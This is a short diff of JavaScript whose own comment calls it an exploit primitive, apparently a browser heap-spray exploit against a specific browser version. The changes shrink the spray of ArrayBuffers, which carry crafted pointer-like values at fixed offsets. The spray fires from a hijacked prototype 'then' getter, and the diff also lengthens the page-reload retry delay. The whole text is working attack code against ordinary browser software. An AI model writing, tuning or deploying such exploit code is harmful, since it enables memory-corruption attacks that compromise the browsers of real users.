@@ -38,9 +38,9 @@ var ctx=null, armed=false, pool=[], fam="", fired=0, mode=0, craftT=0n, craftCap
 var srcView=null;
 function swarm(){
   /* Keep the exploit primitive alive but cap allocations for the 14.05
-     browser memory limit: 5 sizes x 24 buffers instead of 448 buffers. */
+     browser memory limit: 3 sizes x 16 buffers instead of 448 buffers. */
   pool=[];
-  for(var s=11;s<=15;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=24; for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
+  for(var s=12;s<=14;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=16; for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
   plog("X1408S-SWARM-CAP","n="+pool.length);
 }
 function installThen(proto){ Object.defineProperty(proto,"then",{configurable:true,get:function(){ fired++; if(!armed) return undefined; armed=false; try{swarm();}catch(e){plog("X1408S-SWARM-ERR",String(e));} return undefined; }}); }
@@ -1748,7 +1748,7 @@ function run(){
                       acAtt++;
                       if(acCanRetry){ try{ sessionStorage.setItem("x1408s_try",""+acAtt); }catch(e){ acCanRetry=false; } }
                       plog("X1408S-RETRY","attempt="+acAtt);
-                      if(acCanRetry && acAtt<5){ plog("X1408S-RETRY-DELAY","ms=1800 attempt="+acAtt); setTimeout(function(){ location.reload(); }, 1800); }
+                      if(acCanRetry && acAtt<5){ plog("X1408S-RETRY-DELAY","ms=4000 attempt="+acAtt); setTimeout(function(){ location.reload(); }, 4000); }
                     }
                     ;
                     return;
